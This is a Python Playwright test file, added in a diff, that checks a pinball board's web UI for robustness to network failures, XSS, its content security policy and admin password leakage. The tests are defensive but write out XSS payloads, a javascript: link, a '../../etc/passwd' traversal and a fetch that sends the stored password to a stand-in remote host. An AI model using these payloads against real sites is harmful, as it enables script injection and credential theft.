@@ -1,0 +1,563 @@
+"""The web UI in a real browser, against the stand-in board of dev/web_dev.py.
+
+These tests batter the page the way a board on bad WiFi, a board that
+restarts, a hostile network and a careless user do, and check three things:
+the page never throws, it comes back by itself once the trouble is over, and
+nothing that reaches it as data ever runs as code or gives away the admin
+password.
+
+They cover the page, not the firmware: the board here is made up. What the
+real routes do is covered by the HIL runs.
+
+Needs the `playwright` package and a Chromium (`python -m playwright install
+chromium`). Set VECTOR_CHROMIUM to use a Chromium that is already installed.
+"""
+
+from __future__ import annotations
+
+import glob
+import json
+import os
+import sys
+import threading
+from http.server import ThreadingHTTPServer
+from pathlib import Path
+
+import pytest
+from playwright.sync_api import sync_playwright
+
+REPO_ROOT = Path(__file__).resolve().parents[2]
+sys.path.insert(0, str(REPO_ROOT / "dev"))
+import web_dev  # noqa: E402
+
+pytestmark = pytest.mark.only_when_changed("src/common/web/**", "src/em/web/**", "dev/web_dev.py", "dev/build.py", "dev/tests/test_web_ui_browser.py")
+
+PASSWORD = web_dev.PASSWORD
+PAGES = ["#/scores", "#/players", "#/about", "#/admin"]
+# every way an answer can be wrong without the connection failing
+BAD_BODIES = ["", "null", "[]", "{}", '"text"', "12", "{not json", "<html>502 Bad Gateway</html>"]
+# text that runs as code on any page that puts it into HTML instead of text
+HOSTILE = '"><img src=x onerror="window.__xss=1"><script>window.__xss=1</script><svg onload="window.__xss=1">'
+
+
+@pytest.fixture(scope="module")
+def chromium():
+    path = os.environ.get("VECTOR_CHROMIUM") or next(iter(glob.glob("/opt/pw-browsers/chromium-*/chrome-linux*/chrome")), None)
+    with sync_playwright() as p:
+        browser = p.chromium.launch(executable_path=path) if path else p.chromium.launch()
+        yield browser
+        browser.close()
+
+
+class Server:
+    def __init__(self, system="sys11", ap=False):
+        self.board = web_dev.Board(system, ap)
+        self.httpd = ThreadingHTTPServer(("127.0.0.1", 0), web_dev.make_handler(self.board, system))
+        self.url = f"http://127.0.0.1:{self.httpd.server_address[1]}"
+        threading.Thread(target=self.httpd.serve_forever, daemon=True).start()
+
+    def close(self):
+        self.httpd.shutdown()
+        self.httpd.server_close()
+
+
+@pytest.fixture(scope="module", autouse=True)
+def built_once():
+    """The stand-in rebuilds the page on every load; once per system is enough here."""
+    real, pages = web_dev.bundle, {}
+    web_dev.bundle = lambda system: pages.setdefault(system, real(system))
+    yield
+    web_dev.bundle = real
+
+
+@pytest.fixture(scope="module")
+def sys11():
+    server = Server("sys11")
+    yield server
+    server.close()
+
+
+@pytest.fixture(scope="module")
+def em():
+    server = Server("em")
+    yield server
+    server.close()
+
+
+class Session:
+    """A browser tab that remembers every uncaught error and every request."""
+
+    def __init__(self, browser, server, logged_in=True, width=1100, height=900):
+        self.server = server
+        self.context = browser.new_context(viewport={"width": width, "height": height})
+        if logged_in:
+            self.context.add_init_script(f"localStorage.setItem('password', '{PASSWORD}')")
+        self.page = self.context.new_page()
+        self.errors = []
+        self.requests = []
+        self.page.on("pageerror", lambda error: self.errors.append(str(error)))
+        # a blocked script or connection shows up on the console, not as an error
+        self.page.on("console", lambda m: self.errors.append(m.text) if "Content Security Policy" in m.text else None)
+        self.page.on("request", self.requests.append)
+
+    def open(self, where="#/scores", settle=500):
+        self.page.goto(f"{self.server.url}/{where}")
+        self.page.wait_for_selector("header.top")
+        self.page.wait_for_timeout(settle)
+
+    def go(self, where, settle=400):
+        self.page.evaluate("where => (location.hash = where)", where)
+        self.page.wait_for_timeout(settle)
+
+    def close(self):
+        self.context.close()
+
+
+@pytest.fixture
+def tab(chromium, sys11):
+    session = Session(chromium, sys11)
+    yield session
+    session.close()
+
+
+def api(route):
+    return route.request.url.split("/api/", 1)[1].split("?")[0]
+
+
+#
+# Every page, as it is meant to work
+#
+@pytest.mark.parametrize("width", [1100, 390])
+@pytest.mark.parametrize("system", ["sys11", "em"])
+def test_every_page_loads_clean(chromium, sys11, em, system, width):
+    session = Session(chromium, sys11 if system == "sys11" else em, width=width)
+    try:
+        session.open()
+        for where in PAGES:
+            session.go(where, 700)
+            assert session.page.locator("main").inner_text().strip(), f"{where} is empty"
+            wide = session.page.evaluate("() => document.documentElement.scrollWidth - innerWidth")
+            assert wide <= 0, f"{where} scrolls sideways by {wide}px at {width}px"
+        assert session.errors == []
+    finally:
+        session.close()
+
+
+def test_setup_page_in_ap_mode(chromium):
+    server = Server("sys11", ap=True)
+    session = Session(chromium, server, logged_in=False)
+    try:
+        session.open("")
+        assert "Setup" in session.page.title() or session.page.locator("main").inner_text()
+        assert session.page.locator("nav.tabs").is_hidden()
+        assert session.errors == []
+    finally:
+        session.close()
+        server.close()
+
+
+@pytest.mark.parametrize(
+    "link,lands",
+    [
+        ("?page=admin", "#/admin"),
+        ("?page=scores", "#/scores"),
+        ("?page=about", "#/about"),
+        ("?page=players", "#/players"),
+        ("?page=<script>window.__xss=1</script>", None),
+        ("?page=javascript:window.__xss=1", None),
+        ("#/nothing/here", None),
+        ("#/admin/<img src=x onerror=window.__xss=1>", None),
+        ("#/../../etc/passwd", None),
+        ("#" + "/a" * 5000, None),
+    ],
+)
+def test_old_and_odd_links_land_on_a_page(tab, link, lands):
+    tab.open(link)
+    if lands:
+        assert tab.page.evaluate("() => location.hash").startswith(lands)
+    assert tab.page.locator("main").inner_text().strip()
+    assert not tab.page.evaluate("() => window.__xss")
+    assert tab.errors == []
+
+
+#
+# A board in trouble
+#
+@pytest.mark.parametrize("status", [500, 502, 503, 404, 429])
+def test_every_request_failing_does_not_break_the_page(tab, status):
+    tab.page.route("**/api/**", lambda route: route.fulfill(status=status, body="no"))
+    tab.open()
+    for where in PAGES:
+        tab.go(where)
+    assert tab.page.locator("header.top").is_visible()
+    assert tab.errors == []
+    # and once the board answers again, so does the page, without a reload
+    tab.page.unroute("**/api/**")
+    tab.go("#/scores", 2500)
+    assert tab.page.locator(".board tr").count() > 0
+    assert tab.errors == []
+
+
+def test_board_off_the_network_then_back(tab):
+    tab.open()
+    assert tab.page.locator(".live b").first.is_visible()
+    tab.page.route("**/api/**", lambda route: route.abort())
+    for where in PAGES:
+        tab.go(where)
+    tab.page.wait_for_timeout(3500)  # a few missed score checks
+    assert tab.errors == []
+    tab.page.unroute("**/api/**")
+    tab.go("#/scores", 4000)
+    assert tab.page.locator(".live b").first.is_visible(), "the live game did not come back"
+    assert tab.errors == []
+
+
+def test_says_so_while_the_board_is_gone_and_refills_when_it_is_back(tab):
+    tab.open("#/admin", 1200)
+    assert tab.page.locator(".lost").is_hidden()
+    filled = tab.page.locator("section[data-id=scoring] .set").count()
+    assert filled > 0
+    tab.page.route("**/api/**", lambda route: route.abort())
+    tab.go("#/scores", 5000)  # a request is tried three times before the board counts as gone
+    assert tab.page.locator(".lost").is_visible(), "nothing says the board cannot be reached"
+    assert "could not be loaded" in tab.page.locator(".board").inner_text()
+    tab.go("#/admin", 1500)  # every part of this page is blank now
+    tab.page.unroute("**/api/**")
+    tab.page.wait_for_timeout(6000)  # no reload, no click: it asks again by itself
+    assert tab.page.locator(".lost").is_hidden()
+    assert tab.page.locator("section[data-id=scoring] .set").count() == filled
+    assert tab.errors == []
+
+
+def test_a_board_that_restarted_gets_its_page_loaded_again(chromium):
+    server = Server("sys11")
+    session = Session(chromium, server)
+    try:
+        session.open(settle=1500)
+        session.page.evaluate("() => (window.__same_page = true)")
+        session.page.route("**/api/**", lambda route: route.abort())
+        session.page.wait_for_timeout(5000)
+        assert session.page.locator(".lost").is_visible()
+        server.board.boot_id += 1  # it came back as a new boot, maybe a new version
+        session.page.unroute("**/api/**")
+        session.page.wait_for_timeout(6000)
+        assert not session.page.evaluate("() => window.__same_page"), "the page of the boot before is still showing"
+        assert session.page.locator(".lost").is_hidden()
+        assert session.errors == []
+    finally:
+        session.close()
+        server.close()
+
+
+def test_one_part_failing_offers_another_try(tab):
+    broken = [True]
+    tab.page.route("**/api/settings/get_tournament_mode", lambda route: route.fulfill(status=500, body="no") if broken[0] else route.continue_())
+    tab.open("#/admin", 4500)  # the page tries a failing answer three times first
+    part = tab.page.locator("section[data-id=scoring]")
+    assert "could not be loaded" in part.inner_text()
+    assert tab.page.locator(".lost").is_hidden(), "one bad answer is not a board that is gone"
+    broken[0] = False
+    part.get_by_role("button", name="Try again").click()
+    tab.page.wait_for_timeout(1000)
+    assert part.locator(".set").count() > 0
+    assert tab.errors == []
+
+
+@pytest.mark.parametrize("body", BAD_BODIES)
+def test_every_answer_wrong_at_once(tab, body):
+    tab.page.route("**/api/**", lambda route: route.fulfill(status=200, body=body))
+    tab.open()
+    for where in PAGES:
+        tab.go(where)
+    assert tab.page.locator("header.top").is_visible()
+    assert tab.errors == []
+
+
+def wrong(body):
+    return lambda route: route.fulfill(status=200, body=body)
+
+
+def test_each_route_wrong_on_its_own(chromium, sys11):
+    """One route at a time answers with nonsense while the rest work, so a
+    page that leans on one answer to draw another part is caught too."""
+    probe = Session(chromium, sys11)
+    probe.open()
+    for where in PAGES:
+        probe.go(where, 700)
+    routes = sorted({r.url.split("/api/", 1)[1].split("?")[0] for r in probe.requests if "/api/" in r.url})
+    probe.close()
+    assert len(routes) > 15, routes
+
+    failures = []
+    for name in routes:
+        for body in ("null", "{}", "[]"):
+            session = Session(chromium, sys11)
+            session.page.route(f"**/api/{name}", wrong(body))
+            session.open(settle=300)
+            for where in PAGES:
+                session.go(where, 300)
+            if session.errors:
+                failures.append((name, body, session.errors[:2]))
+            session.close()
+    assert not failures, "\n".join(map(str, failures))
+
+
+@pytest.mark.parametrize(
+    "report",
+    [
+        {},
+        {"GameActive": True},
+        {"GameActive": True, "Scores": []},
+        {"GameActive": True, "Scores": None, "PlayerUp": 1},
+        {"GameActive": True, "Scores": [-5, "12", None, 3.7], "PlayerUp": 9, "BallInPlay": -1, "PlayersInGame": 99},
+        {"GameActive": True, "Scores": [10**15, 0, 0, 0], "PlayerUp": 1, "BallInPlay": "<b>2</b>", "PlayersInGame": 1},
+        {"GameActive": "yes", "Scores": [1, 2, 3, 4, 5, 6], "PlayerUp": "2"},
+        {"GameActive": False, "Scores": [0, 0, 0, 0]},
+    ],
+)
+def test_odd_game_reports(tab, report):
+    tab.context.add_init_script("localStorage.setItem('graph', '1')")
+    answers = [report, {"GameActive": True, "Scores": [100, 0, 0, 0], "PlayerUp": 1, "BallInPlay": 1, "PlayersInGame": 1}]
+    tab.page.route("**/api/game/status", lambda route: route.fulfill(status=200, body=json.dumps(answers[len(tab.requests) % 2])))
+    tab.open(settle=5000)
+    assert tab.page.locator(".board").is_visible()
+    assert not tab.page.evaluate("() => window.__xss")
+    assert tab.errors == []
+
+
+def test_scores_going_down_and_games_restarting(tab):
+    tab.context.add_init_script("localStorage.setItem('graph', '1')")
+    steps = [[0, 0], [5000, 0], [9000000, 0], [100, 0], [0, 0], [50, 70], [50, 70], [10**9, 70], [0, 0]]
+    seen = []
+
+    def answer(route):
+        scores = steps[min(len(seen), len(steps) - 1)]
+        seen.append(1)
+        route.fulfill(status=200, body=json.dumps({"GameActive": True, "Scores": scores + [0, 0], "PlayerUp": 1 + len(seen) % 2, "BallInPlay": 1 + len(seen) // 3, "PlayersInGame": 2}))
+
+    tab.page.route("**/api/game/status", answer)
+    tab.open(settle=1500 * len(steps) + 1500)
+    assert len(seen) >= len(steps)
+    assert tab.page.locator(".live b").first.inner_text() == "0"
+    assert tab.errors == []
+
+
+def test_leaving_a_page_stops_its_work(tab):
+    tab.open()
+    for _ in range(40):  # back and forth, faster than any request answers
+        for where in PAGES:
+            tab.page.evaluate("where => (location.hash = where)", where)
+    tab.go("#/about", 2500)
+    tab.requests.clear()
+    nodes = tab.page.evaluate("() => document.querySelectorAll('*').length")
+    tab.page.wait_for_timeout(4000)
+    polls = [r.url for r in tab.requests if "/api/game/status" in r.url or "/api/leaders" in r.url]
+    assert polls == [], "the scores page kept asking after it was left"
+    assert tab.page.evaluate("() => document.querySelectorAll('*').length") <= nodes + 5
+    assert tab.page.evaluate("() => document.querySelectorAll('.fx, dialog').length") == 0
+    assert tab.errors == []
+
+
+def test_update_cut_off_part_way(tab):
+    def cut(route):
+        route.fulfill(status=200, body='{"log": "Writing file 1", "percent": 10}{"log": "Writ')
+
+    tab.page.route("**/api/update/apply", cut)
+    tab.open("#/admin/updates", 1500)
+    button = tab.page.locator("section[data-id=updates] button").first
+    if button.is_enabled():
+        button.click()
+        tab.page.locator("dialog[open] footer button").last.click()
+        tab.page.wait_for_timeout(3000)
+    assert tab.errors == []
+
+
+#
+# Nothing that arrives as data runs as code
+#
+def poison(value):
+    if isinstance(value, str):
+        return HOSTILE
+    if isinstance(value, list):
+        return [poison(v) for v in value]
+    if isinstance(value, dict):
+        # the names of things are data too: an address, a network, a setting
+        return {(HOSTILE if not k.isidentifier() else k): poison(v) for k, v in value.items()}
+    return value
+
+
+@pytest.mark.parametrize("system", ["sys11", "em"])
+def test_hostile_text_everywhere_is_shown_as_text(chromium, sys11, em, system):
+    """Player names, initials, network names, other games' names, faults and
+    every other string the board hands over, all replaced with markup that
+    runs a script if it is ever put on the page as HTML."""
+    session = Session(chromium, sys11 if system == "sys11" else em)
+
+    def hostile(route):
+        answer = route.fetch()
+        if api(route) in ("auth/challenge", "update/check"):  # the login must work; release notes are signed HTML
+            return route.fulfill(response=answer)
+        try:
+            body = json.dumps(poison(answer.json()))
+        except Exception:
+            body = HOSTILE
+        route.fulfill(status=answer.status, body=body)
+
+    try:
+        session.page.route("**/api/**", hostile)
+        session.open(settle=1500)
+        for where in PAGES + ["#/admin/network", "#/admin/score_data", "#/scores"]:
+            session.go(where, 900)
+            for tab_button in session.page.locator(".seg button").all():
+                tab_button.click()
+                session.page.wait_for_timeout(300)
+        session.page.locator(".claimbar").click(timeout=2000) if session.page.locator(".claimbar").is_visible() else None
+        session.page.wait_for_timeout(500)
+        assert not session.page.evaluate("() => window.__xss"), "text from the board ran as a script"
+        assert session.page.evaluate("() => document.querySelectorAll('img[src=x], svg[onload], main script').length") == 0
+        assert HOSTILE[:20] in session.page.content().replace("&quot;", '"').replace("&gt;", ">").replace("&lt;", "<"), "the hostile text never reached the page, so this proved nothing"
+        assert [e for e in session.errors if "Content Security Policy" in e] == []
+    finally:
+        session.close()
+
+
+def test_policy_stops_a_script_even_if_one_gets_onto_the_page(tab):
+    """The second line of defence: release notes are the one place HTML from
+    outside is shown as HTML. They are signed, but if a script ever got in
+    that way, or any other, the page's policy must refuse to run it."""
+    notes = 'Fixes.<img src=x onerror="window.__xss=1"><script>window.__xss=1</script><a href="javascript:window.__xss=1" id=bad>x</a>'
+    tab.page.route("**/api/update/check", lambda route: route.fulfill(status=200, body=json.dumps({"version": "9.9.9", "notes": notes, "url": "http://x/u.json", "sha256": "0" * 64})))
+    tab.open("#/admin/updates", 1500)
+    assert tab.page.locator(".notes").count() == 1
+    tab.page.evaluate("() => { const s = document.createElement('script'); s.textContent = 'window.__xss = 1'; document.body.append(s); }")
+    tab.page.evaluate("() => document.getElementById('bad') && document.getElementById('bad').click()")
+    tab.page.wait_for_timeout(300)
+    assert not tab.page.evaluate("() => window.__xss")
+    # text handed to a timer is run the way eval runs it, and is refused the same way
+    tab.page.evaluate("() => setTimeout('window.__xss = 1', 0)")
+    tab.page.wait_for_timeout(200)
+    assert not tab.page.evaluate("() => window.__xss")
+    # and the page cannot be made to send anything to another machine
+    outcome = tab.page.evaluate("() => fetch('http://203.0.113.9/steal?' + localStorage.getItem('password')).then(() => 'sent', () => 'refused')")
+    assert outcome == "refused"
+
+
+def test_policy_is_in_the_page_and_names_only_its_own_script(sys11):
+    import base64
+    import hashlib
+    import re
+
+    page = web_dev.bundle("sys11").decode()
+    policy = re.search(r'<meta http-equiv="Content-Security-Policy" content="([^"]+)">', page)
+    assert policy, "the built page has no content security policy"
+    scripts = re.findall(r"<script>(.*?)</script>", page, re.S)
+    assert len(scripts) == 1
+    digest = base64.b64encode(hashlib.sha256(scripts[0].encode()).digest()).decode()
+    assert f"script-src 'sha256-{digest}'" in policy.group(1)
+    assert "default-src 'none'" in policy.group(1)
+    assert "connect-src 'self'" in policy.group(1)
+    assert "unsafe-eval" not in policy.group(1)
+    assert "script-src 'unsafe-inline'" not in policy.group(1)
+    assert page.index("Content-Security-Policy") < page.index("<script>")
+
+
+#
+# The admin password
+#
+def secrets_in(requests, secret):
+    leaks = []
+    for request in requests:
+        headers = json.dumps(request.headers)
+        if secret in request.url or secret in headers or secret in (request.post_data or ""):
+            leaks.append(request.url)
+    return leaks
+
+
+def login(session, password, stay=False):
+    dialog = session.page.locator("dialog[open]")
+    dialog.locator("input[type=password]").fill(password)
+    if stay:
+        dialog.locator("input[type=checkbox]").check()
+    dialog.locator("footer button").last.click()
+
+
+def test_password_never_leaves_the_browser(chromium, sys11):
+    session = Session(chromium, sys11, logged_in=False)
+    try:
+        session.open("#/admin/scoring", 1000)
+        session.page.locator("section[data-id=scoring] input.switch").first.click()
+        login(session, PASSWORD)
+        session.page.wait_for_timeout(1200)
+        signed = [r for r in session.requests if "x-auth-hmac" in r.headers]
+        assert signed, "nothing was sent with the login, so this proved nothing"
+        assert secrets_in(session.requests, PASSWORD) == []
+        # not asked to stay logged in: nothing is kept once the tab is gone
+        assert session.page.evaluate("() => JSON.stringify(localStorage) + JSON.stringify(sessionStorage) + document.cookie").find(PASSWORD) == -1
+        assert PASSWORD not in session.page.evaluate("() => [...document.querySelectorAll('input')].map((i) => i.value)")
+        assert PASSWORD not in session.page.url
+        assert session.errors == []
+    finally:
+        session.close()
+
+
+def test_wrong_password_is_refused_and_forgotten(chromium, sys11):
+    session = Session(chromium, sys11, logged_in=False)
+    try:
+        before = dict(sys11.board.settings)
+        session.open("#/admin/scoring", 1000)
+        session.page.locator("section[data-id=scoring] input.switch").first.click()
+        login(session, "not-the-password", stay=True)
+        session.page.wait_for_timeout(1200)
+        assert sys11.board.settings == before, "a setting changed without the password"
+        assert session.page.evaluate("() => localStorage.getItem('password')") is None
+        assert session.page.locator(".toast").count() >= 1
+        # the next try asks again and the right one works
+        session.page.locator("section[data-id=scoring] input.switch").first.click()
+        login(session, PASSWORD, stay=True)
+        session.page.wait_for_timeout(1200)
+        assert sys11.board.settings != before
+        assert session.page.evaluate("() => localStorage.getItem('password')") == PASSWORD
+        # logging out forgets it
+        session.page.locator("header.top button[title='Log out'], header.top .logout").first.click()
+        assert session.page.evaluate("() => localStorage.getItem('password')") is None
+        assert session.errors == []
+    finally:
+        sys11.board.settings.update(before)
+        session.close()
+
+
+def test_a_signed_request_cannot_be_replayed(chromium, sys11):
+    session = Session(chromium, sys11)
+    try:
+        session.open("#/admin/scoring", 1000)
+        session.page.locator("section[data-id=scoring] input.switch").first.click()
+        session.page.wait_for_timeout(1000)
+        signed = [r for r in session.requests if "x-auth-hmac" in r.headers and r.method == "POST"]
+        assert signed
+        first = signed[0]
+        again = session.context.request.post(
+            first.url, headers={"x-auth-challenge": first.headers["x-auth-challenge"], "x-auth-hmac": first.headers["x-auth-hmac"], "content-type": "application/json"}, data=first.post_data
+        )
+        assert again.status == 401
+        # each request is signed with a fresh challenge
+        challenges = [r.headers["x-auth-challenge"] for r in session.requests if "x-auth-challenge" in r.headers]
+        assert len(set(challenges)) == len(challenges)
+    finally:
+        session.close()
+
+
+def test_cancelling_the_login_changes_nothing(chromium, sys11):
+    session = Session(chromium, sys11, logged_in=False)
+    try:
+        before = dict(sys11.board.settings)
+        session.open("#/admin/scoring", 1000)
+        switch = session.page.locator("section[data-id=scoring] input.switch").first
+        was = switch.is_checked()
+        switch.click()
+        session.page.locator("dialog[open] footer button").first.click()
+        session.page.wait_for_timeout(500)
+        assert sys11.board.settings == before
+        assert switch.is_checked() == was, "the switch shows a change that was never made"
+        assert session.errors == []
+    finally:
+        session.close()
